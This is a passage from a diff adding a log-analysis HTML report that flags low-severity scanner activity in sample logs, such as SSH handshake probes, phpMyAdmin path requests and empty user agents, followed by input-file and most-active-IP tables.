+samples/access.log:420: 203.0.113.10 - - [21/Dec/2026:09:30:19 +0000] &quot;GET /phpmyadmin.bak HTTP/1.1&quot; 404 533 &quot;-&quot; &quot;gobuster/3.6&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>SSH probing from 198.51.100.200</h3>
+<div>6 connections that never completed the SSH handshake (typical of scanners).</div>
+<div class="meta">rule <code>ssh_probe</code> &middot; 6 events &middot; 2026-12-21 10:00:28 UTC &rarr; 2026-12-21 10:04:42 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/auth.log:41: Dec 21 10:00:28 bastion sshd[5378]: Did not receive identification string from 198.51.100.200 port 55912
+samples/auth.log:42: Dec 21 10:01:26 bastion sshd[5379]: Did not receive identification string from 198.51.100.200 port 43592
+samples/auth.log:43: Dec 21 10:01:58 bastion sshd[5380]: Did not receive identification string from 198.51.100.200 port 36597
+samples/auth.log:45: Dec 21 10:03:12 bastion sshd[5385]: Did not receive identification string from 198.51.100.200 port 40498
+samples/auth.log:46: Dec 21 10:03:42 bastion sshd[5392]: Did not receive identification string from 198.51.100.200 port 55906</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>Possible admin panel probe attempt from 192.0.2.150</h3>
+<div>1 request matching the &#x27;admin panel probe&#x27; pattern.</div>
+<div class="meta">rule <code>suspicious_request</code> &middot; 1 events &middot; 2026-12-21 12:44:27 UTC &rarr; 2026-12-21 12:44:27 UTC</div>
+<details><summary>Evidence (1 lines)</summary><pre>samples/access.log:1160: 192.0.2.150 - - [21/Dec/2026:12:44:27 +0000] &quot;GET /phpmyadmin/index.php HTTP/1.1&quot; 404 498 &quot;-&quot; &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>Suspicious user agent (empty user agent) from 198.51.100.200</h3>
+<div>1 request sent without a User-Agent header.</div>
+<div class="meta">rule <code>suspicious_user_agent</code> &middot; 1 events &middot; 2026-12-21 13:00:00 UTC &rarr; 2026-12-21 13:00:00 UTC</div>
+<details><summary>Evidence (1 lines)</summary><pre>samples/access.log:1229: 198.51.100.200 - - [21/Dec/2026:13:00:00 +0000] &quot;\x16\x03\x01\x02\x00\x01&quot; 400 157 &quot;-&quot; &quot;-&quot;</pre></details>
+</section>
+<section class="finding" style="--sev:var(--low)">
+<h3><span class="badge">low</span>Suspicious user agent (empty user agent) from 198.51.100.31</h3>
+<div>5 requests sent without a User-Agent header.</div>
+<div class="meta">rule <code>suspicious_user_agent</code> &middot; 5 events &middot; 2026-12-21 17:01:45 UTC &rarr; 2026-12-21 17:05:54 UTC</div>
+<details><summary>Evidence (5 lines)</summary><pre>samples/access.log:2191: 198.51.100.31 - - [21/Dec/2026:17:01:45 +0000] &quot;GET / HTTP/1.1&quot; 200 9513 &quot;-&quot; &quot;-&quot;
+samples/access.log:2199: 198.51.100.31 - - [21/Dec/2026:17:03:57 +0000] &quot;GET / HTTP/1.1&quot; 200 10472 &quot;-&quot; &quot;-&quot;
+samples/access.log:2208: 198.51.100.31 - - [21/Dec/2026:17:05:33 +0000] &quot;GET / HTTP/1.1&quot; 200 25469 &quot;-&quot; &quot;-&quot;
+samples/access.log:2209: 198.51.100.31 - - [21/Dec/2026:17:05:35 +0000] &quot;GET / HTTP/1.1&quot; 200 9269 &quot;-&quot; &quot;-&quot;
+samples/access.log:2212: 198.51.100.31 - - [21/Dec/2026:17:05:54 +0000] &quot;GET / HTTP/1.1&quot; 200 38401 &quot;-&quot; &quot;-&quot;</pre></details>
+</section>
+<h2>Input files</h2><table><tr><th>File</th><th>Format</th><th>Lines</th><th>Events</th><th>Unparsed</th></tr>
+<tr><td><code>samples/access.log</code></td><td>access</td><td>3,002</td><td>3,002</td><td>0</td></tr>
+<tr><td><code>samples/app.jsonl</code></td><td>json</td><td>869</td><td>869</td><td>0</td></tr>
+<tr><td><code>samples/auth.log</code></td><td>ssh</td><td>400</td><td>258</td><td>0</td></tr>
+</table>
+<h2>Most active IPs</h2><table><tr><th>IP</th><th>Events</th></tr>
+<tr><td><code>10.0.0.5</code></td><td>144</td></tr>
+<tr><td><code>203.0.113.10</code></td><td>120</td></tr>
+<tr><td><code>203.0.113.200</code></td><td>120</td></tr>
+<tr><td><code>198.51.100.23</code></td><td>90</td></tr>
+<tr><td><code>203.0.113.45</code></td><td>65</td></tr>
+<tr><td><code>198.51.100.99</code></td><td>40</td></tr>
+<tr><td><code>10.1.2.3</code></td><td>30</td></tr>
+<tr><td><code>203.0.113.66</code></td><td>24</td></tr>
+<tr><td><code>198.51.100.77</code></td><td>19</td></tr>
+<tr><td><code>192.0.2.150</code></td><td>8</td></tr>
+</table>
+<footer>Generated by <a href="https://github.com/abdulrehmanh1678-hub/loghound" style="color:inherit">loghound</a>.</footer>
+</main></body></html>
